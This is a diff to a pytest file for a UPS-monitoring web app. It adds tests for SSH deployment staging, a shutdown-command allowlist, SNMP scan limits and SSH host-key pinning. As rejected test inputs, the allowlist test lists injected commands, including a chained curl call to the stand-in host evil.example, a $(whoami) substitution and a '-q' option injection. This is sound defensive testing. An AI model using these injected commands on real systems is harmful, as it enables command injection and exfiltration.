@@ -5,11 +5,17 @@ from __future__ import annotations
 import io
 from pathlib import Path
 from unittest.mock import MagicMock, patch
+import paramiko
 import pytest
 
+from app.models.schemas import SnmpScanRequest, validate_safe_shutdown_command
 from app.nut.scanner import parse_snmp_scanner_output
 from app.services.crypto import SecretBox
-from app.services.ssh_deployer import build_remote_client_files, deploy_nut_client_ssh
+from app.services.ssh_deployer import (
+    _TofuOrPinnedHostKeyPolicy,
+    build_remote_client_files,
+    deploy_nut_client_ssh,
+)
 
 
 def test_secret_box_roundtrip_and_persistence(tmp_path: Path) -> None:
@@ -142,12 +148,72 @@ async def test_deploy_nut_client_ssh_mocked() -> None:
     assert res.ok is True
     assert res.error is None
     assert len(res.steps) >= 4
-    assert "/tmp/webnut-nut.conf" in uploaded
-    assert "/tmp/webnut-upsmon.conf" in uploaded
-    assert "MODE=netclient" in uploaded["/tmp/webnut-nut.conf"].getvalue()
+    nut_paths = [p for p in uploaded if p.startswith("/tmp/.webnut-stage-") and p.endswith("/nut.conf")]
+    upsmon_paths = [
+        p for p in uploaded if p.startswith("/tmp/.webnut-stage-") and p.endswith("/upsmon.conf")
+    ]
+    assert len(nut_paths) == 1
+    assert len(upsmon_paths) == 1
+    assert any("mkdir -m 700" in c for c in commands_run)
+    assert "MODE=netclient" in uploaded[nut_paths[0]].getvalue()
     assert (
         "MONITOR proxmox_1@10.10.0.2 1 upsmon_remote nut-pw-secret secondary"
-        in uploaded["/tmp/webnut-upsmon.conf"].getvalue()
+        in uploaded[upsmon_paths[0]].getvalue()
     )
     assert any("systemctl enable --now nut-monitor" in c for c in commands_run)
     fake_client.close.assert_called_once()
+
+
+def test_shutdown_command_allowlist_and_snmp_bounds() -> None:
+    assert validate_safe_shutdown_command("sudo -S shutdown -h now") == "sudo -S shutdown -h now"
+    assert validate_safe_shutdown_command("/sbin/shutdown -h +0") == "/sbin/shutdown -h +0"
+    assert validate_safe_shutdown_command("systemctl poweroff") == "systemctl poweroff"
+    assert validate_safe_shutdown_command("midclt call system.shutdown") == "midclt call system.shutdown"
+
+    for bad_cmd in (
+        "sudo -S shutdown -h now; curl http://evil.example/x",
+        "/bin/bash -c 'id'",
+        "python3 -c 'import os'",
+        "shutdown $(whoami)",
+    ):
+        with pytest.raises(ValueError):
+            validate_safe_shutdown_command(bad_cmd)
+
+    valid_scan = SnmpScanRequest(
+        start_ip="192.168.1.1",
+        end_ip="192.168.1.254",
+        community="public",
+        snmp_version="v2c",
+    )
+    assert valid_scan.start_ip == "192.168.1.1"
+
+    # Public Internet IP rejected
+    with pytest.raises(ValueError):
+        SnmpScanRequest(start_ip="8.8.8.1", end_ip="8.8.8.10", community="public")
+
+    # Range > 1024 IPs rejected
+    with pytest.raises(ValueError):
+        SnmpScanRequest(start_ip="10.0.0.1", end_ip="10.0.10.1", community="public")
+
+    # CLI option injection community string rejected
+    with pytest.raises(ValueError):
+        SnmpScanRequest(start_ip="192.168.1.1", end_ip="192.168.1.5", community="-q")
+
+
+def test_tofu_ssh_host_key_pinning() -> None:
+    key1 = paramiko.RSAKey.generate(1024)
+    key2 = paramiko.RSAKey.generate(1024)
+
+    # First connection (no pinned key) records TOFU key
+    tofu = _TofuOrPinnedHostKeyPolicy("")
+    tofu.missing_host_key(MagicMock(), "10.0.0.10", key1)
+    assert tofu.observed_host_key.startswith("ssh-rsa ")
+
+    # Matching pinned key succeeds
+    pinned_ok = _TofuOrPinnedHostKeyPolicy(tofu.observed_host_key)
+    pinned_ok.missing_host_key(MagicMock(), "10.0.0.10", key1)
+
+    # Mismatched host key raises SSHException (MITM protection)
+    pinned_mismatch = _TofuOrPinnedHostKeyPolicy(tofu.observed_host_key)
+    with pytest.raises(paramiko.SSHException):
+        pinned_mismatch.missing_host_key(MagicMock(), "10.0.0.10", key2)
